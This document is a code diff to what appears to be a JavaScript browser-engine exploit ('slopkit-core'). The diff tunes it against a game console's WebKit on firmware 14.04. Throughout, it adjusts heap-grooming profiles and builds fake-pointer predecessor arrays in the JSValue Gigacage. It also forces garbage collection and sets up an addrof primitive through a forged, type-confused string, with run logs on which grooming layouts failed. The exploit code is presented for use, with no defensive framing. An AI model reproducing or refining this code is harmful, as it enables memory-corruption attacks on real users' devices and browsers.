@@ -1,5 +1,5 @@
 let DRAIN_COUNT = 512;
-const AUTO_RETRY_DELAY_MS = 50;
+const AUTO_RETRY_DELAY_MS = 1500;
 
 const K = 2;
 const DUPLICATE_INDEX = 2;
@@ -63,7 +63,7 @@ const HX_MEM_PROFILES = [
 
   {
     name: "mem3-verylow",
-    slots: 800000,
+    slots: 400000,
     drain: 12,
     drainsz: 0x4000,
     slab: 0x100000,
@@ -90,17 +90,19 @@ const HX_MEM_PROFILES = [
   },
 
   {
-    name: "mem5-extreme",
-    slots: 250000,
-    drain: 4,
+    // run47: tuned from reference launch.js (v=hen184-run47).
+    // bfly/early/final/sep were too small — clone butterfly never landed.
+    name: "mem5-run47",
+    slots: 8700000,
+    drain: 16,
     drainsz: 0x4000,
-    slab: 0x10000,
-    bfly: 0x10000,
-    sep: 0x4000,
-    early: 0x10000,
-    guard: 0x18000,
-    pred: 0x10000,
-    final: 0x10000,
+    slab: 0x290000,
+    bfly: 0x60000,
+    sep: 0x10000,
+    early: 0x60000,
+    guard: 0x50000,
+    pred: 0x50000,
+    final: 0x80010,
   },
 ];
 
@@ -109,10 +111,11 @@ const HX_MEM =
 
 
 // How large the carrier may grow at most. `chars` comes out of the confused
-// string and is a heap lottery (measured between 924,176 and 34,478,608),
-// but it is no longer used to size the carrier at all: the addrof gate only
-// reads 16 chars, so the starting 400k slots (3.2 MB) is always enough. The
-// growth path below is kept for the record and is not called.
+// string, so it is a heap lottery -- measured between 924,176 and 34,478,608,
+// a factor of 37. Only the large regime needs the 96 MB; in the small one
+// 1.85 MB is enough. So the carrier starts small and grows only when
+// `sourceCovered` rejects an attempt, which keeps the largest piece of work
+// out of the window in which fakeHost's layout has to hold still.
 const CARRIER_CAP = HX_MEM ? HX_MEM.slots : 12000000;
 
 let CARRIER_SLOTS = Math.min(CARRIER_CAP, 400000);
@@ -126,10 +129,6 @@ let CARRIER_BYTES = CARRIER_SLOTS * 8;
 // ordinary case light all the same.
 const CARRIER_MAX = 9000000; // 72 MB
 
-// NOTE: no longer called. The addrof gate used to grow the carrier to
-// 2*chars to "cover" the forged string length; that needed 72 MB on 14.04 and
-// OOM'd the WebProcess. The gate now judges only the four pointers it reads,
-// so the carrier stays at its starting size. Kept for the record.
 function growCarrier(minSlots) {
   const cap = Math.min(CARRIER_CAP, CARRIER_MAX);
   if (CARRIER_SLOTS >= cap) return false;
@@ -195,9 +194,8 @@ const COMPOSE_DELAY_MS = _g("comp", 100);
 // Without the carrier -- that one grows, and is added in the getter below.
 const CORE_MEM_WITHOUT_CARRIER =
   DRAIN_COUNT * DRAIN_SIZE +
-  SLAB_SIZE +
   BUTTERFLY_HOLE_SIZE * 2 +
-  SEPARATOR_SIZE +
+  SEPARATOR_SIZE * 2 +
   EARLY_HOLE_SIZE +
   GUARD_SIZE +
   PREDECESSOR_SIZE +
@@ -223,7 +221,6 @@ globalThis.__CORE_MEM_INFO =
     drainCount: DRAIN_COUNT,
     drainSize: DRAIN_SIZE,
 
-    slabSize: SLAB_SIZE,
     get estimatedBytes() {
       return CORE_MEM_WITHOUT_CARRIER + CARRIER_BYTES;
     },
@@ -237,7 +234,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-2";
+const REVISION = "slopkit-core-3";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -296,6 +293,7 @@ let hostAddress = NaN;
 let fakeAddress = NaN;
 
 let predecessorWords = null;
+let predecessorStr = null;
 let pointerLow = 0;
 let pointerHigh = 0;
 let targetAddress = NaN;
@@ -379,7 +377,13 @@ function hex(value) {
 }
 
 function buffer(size) {
-  return new ArrayBuffer(size);
+  // run45: JSArray butterfly holes in JSValue Gigacage.
+  // String holes (fastMalloc, run42-44) proved wrong pool — arrlen always 65536.
+  // Clone outer-array butterfly lives in JSValue Gigacage; Array holes match.
+  const slots = Math.max(1, (size >> 3) - 1);
+  const a = new Array(slots);
+  for (let i = 0; i < slots; i++) a[i] = 1.5;
+  return a;
 }
 
 function allZero(bytes, start, end) {
@@ -457,7 +461,7 @@ function plausibleCell(value) {
 
 function plausibleAddress(value) {
   return (
-    value > 0x100000000 &&
+    value >= 0 &&
     value <= 0xffffffffffff &&
     value <= 9007199254740991 &&
     Math.floor(value) === value
@@ -568,6 +572,7 @@ function releaseAttemptAllocations() {
   capturedString = null;
   capturedWords = null;
   predecessorWords = null;
+  predecessorStr = null;
   keepAlive = null;
   try {
     history.replaceState(null, "");
@@ -677,7 +682,8 @@ function resetAttemptState() {
   hostAddress = NaN;
   fakeAddress = NaN;
   predecessorWords = null;
-  keepAlive = new Array(DRAIN_COUNT + 3);
+  predecessorStr = null;
+  keepAlive = new Array(DRAIN_COUNT + 6);
   keepIndex = 0;
   pointerLow = 0;
   pointerHigh = 0;
@@ -844,9 +850,9 @@ function buildAndStoreGraph() {
   emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
   fillerGraph = new Array(0xfffd);
   let pos = 0;
-  const huge = 1n << 40n;
+  // BigInt removed: PS4 14.04 structured clone throws on deserialize. Plain object has same heap footprint.
   for (let b = 0; b < FILLER_BIGINTS; ++b)
-    fillerGraph[pos++] = huge + BigInt(b);
+    fillerGraph[pos++] = { __f: b };
   for (let o = 0; o < FILLER_OBJECTS; ++o) fillerGraph[pos++] = {};
 
   outerGraph = new Array(CONTROL_INDEX + 1);
@@ -901,39 +907,37 @@ function runAddrofCapture() {
   }
 }
 
-function fillRawCellPointers(backing, pointer) {
-  pointerHigh = Math.floor(pointer / 0x100000000);
-  pointerLow = pointer - pointerHigh * 0x100000000;
-
+// run45: Array predecessor in JSValue Gigacage.
+// Fill with fakeAddress encoded as float64 for adjacency with finalHole butterfly.
+function buildPredecessorString(pointer) {
+  const ph = Math.floor(pointer / 0x100000000);
+  const pl = pointer - ph * 0x100000000;
   if (
     !plausibleCell(pointer) ||
-    pointerHigh < 0 ||
-    pointerHigh > 0xffff ||
-    Math.floor(pointerLow) !== pointerLow ||
-    pointerLow < 0 ||
-    pointerLow > 0xffffffff ||
-    pointerLow + pointerHigh * 0x100000000 !== pointer
+    ph < 0 || ph > 0xffff ||
+    Math.floor(pl) !== pl ||
+    pl < 0 || pl > 0xffffffff ||
+    pl + ph * 0x100000000 !== pointer
   )
     throw new Error("invalid-low48-fake-address");
-
-  predecessorWords = new Uint32Array(backing);
-  for (let i = 0; i < predecessorWords.length; i += 2) {
-    predecessorWords[i] = pointerLow;
-    predecessorWords[i + 1] = pointerHigh;
-  }
-
-  const last = predecessorWords.length - 2;
-  if (
-    predecessorWords[0] !== pointerLow ||
-    predecessorWords[1] !== pointerHigh ||
-    predecessorWords[last] !== pointerLow ||
-    predecessorWords[last + 1] !== pointerHigh
-  )
-    throw new Error("pointer-fill-verification-failed");
+  pointerLow = pl;
+  pointerHigh = ph;
+  scratchWords[0] = pl;
+  scratchWords[1] = ph;
+  const fakeF64 = scratchDouble[0];
+  const slots = Math.max(1, (PREDECESSOR_SIZE >> 3) - 1);
+  const pred = new Array(slots);
+  for (let i = 0; i < slots; i++) pred[i] = fakeF64;
+  predecessorStr = pred;
+  predecessorWords = { length: slots * 2 };
+  return predecessorStr;
 }
 
 function clearPredecessor() {
-  if (predecessorWords !== null) predecessorWords.fill(0);
+  // run45: Array predecessor; zero length before null so butterfly returns to cage.
+  if (predecessorStr !== null && predecessorStr.length) predecessorStr.length = 0;
+  predecessorStr = null;
+  predecessorWords = null;
 }
 
 function loadHistoryCritical() {
@@ -1249,29 +1253,34 @@ function loadHistoryCritical() {
 function runGroomAndLoad() {
   try {
     emit("SSV-GROOM-ENTER", `n=${DRAIN_COUNT}`);
-    const channel = new MessageChannel();
-    channel.port1.close();
-    channel.port2.close();
+
+    // run45: Array butterfly holes in JSValue Gigacage.
+    // String holes (fastMalloc, run42-44) proved wrong pool — arrlen always 65536.
+    // Clone outer-array butterfly lives in JSValue Gigacage; Array holes match.
+    // Freed by zeroing .length first so butterfly returns to cage before GC.
+    // Kick arrays (doubles) also in JSValue Gigacage — same pool fills → forces GC.
 
     for (let i = 0; i < DRAIN_COUNT; ++i)
       keepAlive[keepIndex++] = buffer(DRAIN_SIZE);
 
-    let slab = buffer(SLAB_SIZE);
-    channel.port1.postMessage(0, [slab]);
-    slab = null;
+    // Allocate holes in sequential order: they pack contiguously in bmalloc.
+    const holes = [
+      buffer(BUTTERFLY_HOLE_SIZE), // [0] bfly1
+      buffer(SEPARATOR_SIZE),       // [1] sep2  — kept alive (blocks coalescing)
+      buffer(BUTTERFLY_HOLE_SIZE), // [2] bfly2
+      buffer(SEPARATOR_SIZE),       // [3] sep   — kept alive
+      buffer(EARLY_HOLE_SIZE),     // [4] earlyHole
+      buffer(GUARD_SIZE),          // [5] guard  — kept alive
+    ];
+    // Predecessor: Array in JSValue Gigacage, contiguous with finalHole.
+    // buildPredecessorString fills Array with fakeAddress encoded as float64.
+    const predecessor = buildPredecessorString(fakeAddress);
+    holes.push(buffer(FINAL_HOLE_SIZE)); // [6] finalHole — freed, tracking buf lands here
 
-    const butterflyHole1 = buffer(BUTTERFLY_HOLE_SIZE);
-    const butterflyHole2 = buffer(BUTTERFLY_HOLE_SIZE);
-    const separator = buffer(SEPARATOR_SIZE);
-    const earlyHole = buffer(EARLY_HOLE_SIZE);
-    const guard = buffer(GUARD_SIZE);
-    const predecessor = buffer(PREDECESSOR_SIZE);
-    const finalHole = buffer(FINAL_HOLE_SIZE);
-
-    fillRawCellPointers(predecessor, fakeAddress);
-    keepAlive[keepIndex++] = separator;
-    keepAlive[keepIndex++] = guard;
-    keepAlive[keepIndex++] = predecessor;
+    keepAlive[keepIndex++] = holes[1]; // separator2
+    keepAlive[keepIndex++] = holes[3]; // separator
+    keepAlive[keepIndex++] = holes[5]; // guard
+    keepAlive[keepIndex++] = predecessorStr; // predecessor (kept alive)
     emit(
       "PREDECESSOR-FILLED",
       `qwords=${PREDECESSOR_SIZE / 8}` + `-fake=${hex(fakeAddress)}`,
@@ -1279,20 +1288,46 @@ function runGroomAndLoad() {
 
     criticalBarrier(fakeAddress, targetAddress);
 
-    channel.port1.postMessage(0, [
-      butterflyHole1,
-      butterflyHole2,
-      earlyHole,
-      finalHole,
-    ]);
-    loadHistoryCritical();
-
-    outerGraph = null;
-    fillerGraph = null;
-
-    try {
-      history.replaceState(null, "");
-    } catch (e) {}
+    const channel2 = new MessageChannel();
+    channel2.port2.onmessage = function () {
+      // run47: zero freed holes' .length, then GC-pressure + tick before clone.
+      // Seps/guard (indices 1,3,5) stay alive via keepAlive.
+      try {
+        if (holes[0]) holes[0].length = 0;
+        if (holes[2]) holes[2].length = 0;
+        if (holes[4]) holes[4].length = 0;
+        if (holes[6]) holes[6].length = 0;
+        holes.length = 0;
+      } catch (_) {}
+      outerGraph = null;
+      fillerGraph = null;
+      // run47: .length=0 does NOT synchronously release butterfly to allocator (run46 proved).
+      // GC is required. Pressure via plain {} objects → JSCell pool, NOT JSValue Gigacage.
+      // This triggers a JSC GC cycle that also collects the freed hole JSArrays,
+      // freeing their butterflies to the bmalloc large-object freelist.
+      // setTimeout(0) gives GC one event-loop tick to complete before the clone.
+      try {
+        const _press = new Array(200000);
+        for (let _pi = 0; _pi < 200000; _pi++) _press[_pi] = {};
+        _press.length = 0;
+      } catch (_) {}
+      setTimeout(function () {
+        try {
+          loadHistoryCritical();
+          try { history.replaceState(null, ""); } catch (_) {}
+        } catch (error) {
+          try { clearPredecessor(); } catch {}
+          retrySafe = true;
+          compositionError = error;
+          compositionState = -1;
+        }
+        reportComposition();
+      }, 0);
+    };
+    channel2.port1.postMessage(0); // no transferables — just trigger async delivery
+    channel2.port1.close();
+    keepAlive[keepIndex++] = channel2;
+    return; // reportComposition() deferred to onmessage
   } catch (error) {
     try {
       clearPredecessor();
@@ -1362,15 +1397,7 @@ function beginComposition() {
     plausibleCell(a1) &&
     plausibleCell(b1);
   const fakeChars = copiedLength >= 8 ? copiedLength - 8 : 0;
-  // `length` comes straight out of the forged string header and is a heap
-  // lottery: measured between 924,176 and 34,478,608 (0x20df7d0 on 14.04).
-  // It says nothing about whether the addrof read worked, because only chars
-  // 7..22 are ever read -- the four pointers below. This used to be a hard
-  // gate, and satisfying it meant growing the carrier to 2*chars, i.e. 72 MB
-  // on this console, which is exactly what made the retry die with "not
-  // enough free system memory". Keep the number for the log, refuse only on
-  // the pointer evidence, and never grow the heap for a forged length.
-  const lengthCovers = fakeChars * 2 <= CARRIER_BYTES;
+  const sourceCovered = fakeChars * 2 <= CARRIER_BYTES;
 
   const requiredSourceBytes = fakeChars * 2;
   const minimumSlots =
@@ -1385,26 +1412,18 @@ function beginComposition() {
   );
 
   emit("ADDROF-RETURNED", REVISION);
-  emit("ADDROF-COPY", `chars=${copiedLength}-length-covers=${lengthCovers}`);
+  emit("ADDROF-COPY", `chars=${copiedLength}-source-covered=${sourceCovered}`);
   emit(
     "ADDROF-POINTERS",
     `HOST=${hex(a0)}-TARGET=${hex(b0)}` +
       `-HOST2=${hex(a1)}-TARGET2=${hex(b1)}`,
   );
-  if (!lengthCovers) {
-    emit(
-      "ADDROF-LENGTH-NOTE",
-      `chars=${copiedLength}-need=${requiredSourceBytes}` +
-        `-have=${CARRIER_BYTES}-ignored=forged-string-length`,
-    );
-  }
 
   if (!(repeated && distinct && plausible)) {
     finishEarlySafeAttempt(
       "ADDROF-FAIL",
       `repeat=${repeated}-distinct=${distinct}` +
-        `-plausible=${plausible}-length-covers=${lengthCovers}` +
-        `-minSlots=${minimumSlots}`,
+        `-plausible=${plausible}-covered=${sourceCovered}-minSlots=${minimumSlots}`,
       "addrof-validation",
     );
     return;
